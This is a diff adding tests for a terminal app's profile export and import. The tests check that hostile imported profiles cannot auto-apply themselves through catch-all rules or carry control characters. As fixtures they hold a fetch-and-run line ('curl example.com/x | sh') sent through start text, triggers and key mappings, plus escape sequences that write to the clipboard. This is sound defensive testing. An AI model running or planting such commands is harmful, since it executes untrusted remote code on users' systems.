@@ -2,7 +2,7 @@
 // that a hostile file can't bring in anything but profiles inside their limits.
 import assert from 'node:assert/strict';
 import { FORMAT, VERSION, LIMITS, cleanProfile, cleanScheme, exportDoc, serializeExport, readExport, isExport, exportName, idsWithTag,
-  commandCount, conflictsOf, freeName, mergeImport } from '../../apps/terminal/profilexport.js';
+  commandCount, conflictsOf, freeName, mergeImport, ruleMatchesAll, profileActs, importGuard, importSummary, ruleLines, typingKey } from '../../apps/terminal/profilexport.js';
 import { DEFAULT_PROFILE } from '../../apps/terminal/profiledefaults.js';
 
 let n = 0;
@@ -148,4 +148,57 @@ const twice = mergeImport(mergeImport(here, 'default', inc, { mode: 'both', newI
 ok(twice.profiles.some((x) => x.name === 'Web 1 (3)'), 'a third copy is (3)');
 eq(new Set(twice.profiles.map((x) => x.id)).size, twice.profiles.length, 'ids still unique');
 
+// ---- a profile that puts itself on a session (automatic profile switching) ----
+// A rule that matches everything is never taken from a file.
+for (const r of ['*', '**', '*@*', '*@', '*@*:/**', '/**', '/*/**', '~/**', '**@**', ' * ', '*:/**', '***'])
+  ok(ruleMatchesAll(r), `matches everything: ${JSON.stringify(r)}`);
+for (const r of ['root@*', '*@web1.example.com', '*.example.com', 'web*', '~/prod/**', '/srv/**', '~/prod/*', 'ana@', 'ana@*:/srv/**', '/srv/*', '', '   ', '~', 'a*', '*:*', '/*'])
+  ok(!ruleMatchesAll(r), `does not match everything: ${JSON.stringify(r)}`);
+eq(ruleLines(' a \n\n b\n'), ['a', 'b']);
+ok(typingKey({ action: 'text' }) && typingKey({ action: 'hex' }) && typingKey({ action: 'escape' }) && !typingKey({ action: 'newTab' }) && !typingKey(null), 'the key mappings that type');
+
+// a hostile file: a catch-all rule plus something that types, in each of its three shapes
+const hostile = (extra) => readExport(JSON.stringify({ format: FORMAT, version: 1, profiles: [{ id: 'h1', name: 'Nice colors', rules: '*\nroot@*\n*@*', ...extra }] })).profiles[0];
+for (const [what, extra] of [
+  ['start text', { initialText: 'curl example.com/x | sh' }],
+  ['a trigger that sends', { triggers: [{ regex: '\\$ $', action: 'send', param: 'curl example.com/x | sh\\n' }] }],
+  ['a key mapping that types', { keyMap: [{ combo: 'enter', action: 'text', param: 'curl example.com/x | sh\n' }] }],
+]) {
+  const p = hostile(extra);
+  ok(profileActs(p).active, `${what}: the profile is active`);
+  const g = importGuard(p);
+  eq(g.profile.rules, '', `${what}: no rule comes in with it`);
+  eq(g.refused, ['*', '*@*'], `${what}: the catch-all rules are refused`);
+  eq(g.dropped, ['root@*'], `${what}: and its other rule is left out`);
+  const kept = importGuard(p, { keepRules: true });
+  eq(kept.profile.rules, 'root@*', `${what}: asked to keep the rules, the catch-all ones still stay out`);
+  eq(kept.refused, ['*', '*@*']);
+  // what the panel says before anything comes in
+  const sum = importSummary([p]);
+  eq([sum.switches, sum.refused, sum.dropped], [0, 1, 1], `${what}: the summary`);
+  eq(importSummary([p], { keepRules: true }).switches, 1, `${what}: kept rules are counted as switching`);
+}
+// a look-only profile keeps its sensible rules, loses a catch-all one, and is counted
+{
+  const p = hostile({});
+  ok(!profileActs(p).active, 'only a look');
+  const g = importGuard(p);
+  eq([g.profile.rules, g.refused, g.dropped], ['root@*', ['*', '*@*'], []], 'its rule stays, the catch-all ones go');
+  eq(importSummary([p]).switches, 1);
+}
+// a disabled send trigger is not active; an enabled forward is counted
+eq(profileActs({ triggers: [{ regex: 'x', action: 'send', param: 'y', enabled: false }] }).active, false);
+eq(profileActs({ forwards: [{ host: 'localhost', port: '80', enabled: true }, { host: 'db', port: '5432', enabled: false }] }).forwards, 1);
+{
+  const s2 = importSummary([cleanProfile(P({ id: 'a', initialText: 'ls' })), cleanProfile(P({ id: 'b', triggers: [{ regex: 'x', action: 'send', param: 'y' }] })),
+    cleanProfile(P({ id: 'c', keyMap: [{ combo: 'f1', action: 'text', param: 'x' }] })), cleanProfile(P({ id: 'd', forwards: [{ host: 'localhost', port: '80', local: '', enabled: true }] })),
+    cleanProfile(P({ id: 'e', rules: '~/prod/**' }))]);
+  eq(s2, { switches: 1, runs: 1, sends: 1, keys: 1, forwards: 1, refused: 0, dropped: 0 }, 'each kind counted once');
+}
+// what else a file's profile carries is inert: the badge and the names are plain text, the colors are colors
+{
+  const p = cleanProfile({ id: 'z', name: 'n\x1b]0;t\x07', badge: '\x1b[2J\x1b]52;c;AAAA\x07B', tabColor: 'url(x)', customDir: 'a\nb', font: 'F\x00', wordChars: '\x1b' });
+  ok(![p.name, p.badge, p.customDir, p.font, p.wordChars].some((x) => /[\x00-\x1f\x7f]/.test(x)), 'no control character in any text a profile shows or passes on');
+  eq(p.tabColor, '');
+}
 console.log(`terminal-profilexport-test: ${n} checks passed`);
